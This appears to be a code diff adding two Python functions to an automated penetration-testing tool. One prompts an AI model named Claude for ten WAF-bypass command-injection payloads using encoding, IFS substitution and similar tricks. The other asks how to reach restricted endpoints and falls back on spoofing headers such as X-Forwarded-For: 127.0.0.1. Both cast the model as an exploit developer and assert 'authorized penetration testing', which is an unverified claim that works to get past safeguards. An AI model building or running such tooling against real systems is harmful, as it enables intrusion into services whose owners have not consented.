@@ -215,3 +215,82 @@ Reply with ONLY the raw payload string, nothing else."""
               "Authorized penetration testing. Reply with the raw payload only.")
 
     return _ask(system, prompt, max_tokens=150)
+
+
+def generate_payloads(endpoint: str, param: str, blocked_response: str,
+                       prior_payloads: list = None) -> list[str]:
+    """Ask Claude to generate multiple bypass payloads based on what's been tried.
+
+    Returns a list of payload strings to try.
+    """
+    prior_str = ''
+    if prior_payloads:
+        prior_str = '\nPayloads already tried (all blocked):\n' + '\n'.join(
+            f'  - {p[:60]}' for p in prior_payloads[-10:]
+        )
+
+    prompt = f"""I'm testing {endpoint} parameter '{param}' for command injection.
+When I send payloads, the server responds with: {blocked_response[:200]}
+{prior_str}
+
+Generate 10 different command injection payloads to run 'id' that bypass this filter.
+Use diverse techniques: newline injection, encoding, globbing, env vars, base64 wrapping,
+IFS substitution, brace expansion, hex, concatenation, etc.
+
+Reply as a JSON array of strings only, no explanation:
+["payload1", "payload2", ...]"""
+
+    system = ("You are an expert exploit developer generating WAF bypass payloads. "
+              "Authorized penetration testing. Reply with a JSON array of raw payload strings only.")
+
+    raw = _ask(system, prompt, max_tokens=500)
+
+    try:
+        if '```' in raw:
+            raw = raw.split('```')[1]
+            if raw.startswith('json'):
+                raw = raw[4:]
+        payloads = json.loads(raw)
+        if isinstance(payloads, list):
+            return [str(p) for p in payloads[:15]]
+    except (json.JSONDecodeError, IndexError):
+        pass
+    return []
+
+
+def analyze_hidden_endpoint(endpoint: str, body: str, status: int) -> dict:
+    """Ask Claude how to access a hidden/restricted endpoint.
+
+    Returns {headers_to_try: [{name: val}], params_to_try: [str], reasoning: str}
+    """
+    prompt = f"""I found endpoint {endpoint} which returns:
+  Status: {status}
+  Body: {body[:300]}
+
+This looks like a hidden or restricted endpoint. How might I access it?
+Consider: custom headers (X-Debug, X-Internal, X-Forwarded-For),
+auth tokens, specific parameter values, HTTP methods.
+
+Reply as JSON:
+{{"headers_to_try": [{{"X-Debug": "true"}}, {{"X-Internal": "1"}}], "params_to_try": ["debug=1", "auth=internal"], "reasoning": "brief"}}"""
+
+    system = ("You are a penetration tester analyzing restricted endpoints. "
+              "Authorized security testing. JSON only, no markdown fences.")
+
+    raw = _ask(system, prompt, max_tokens=300)
+
+    try:
+        if '```' in raw:
+            raw = raw.split('```')[1]
+            if raw.startswith('json'):
+                raw = raw[4:]
+        return json.loads(raw)
+    except (json.JSONDecodeError, IndexError):
+        return {
+            'headers_to_try': [
+                {'X-Debug': 'true'}, {'X-Debug': '1'}, {'X-Debug': 'ares-internal'},
+                {'X-Internal': 'true'}, {'X-Forwarded-For': '127.0.0.1'},
+            ],
+            'params_to_try': ['debug=1', 'auth=internal', 'key=debug'],
+            'reasoning': raw[:200] if raw else 'AI parse failed',
+        }
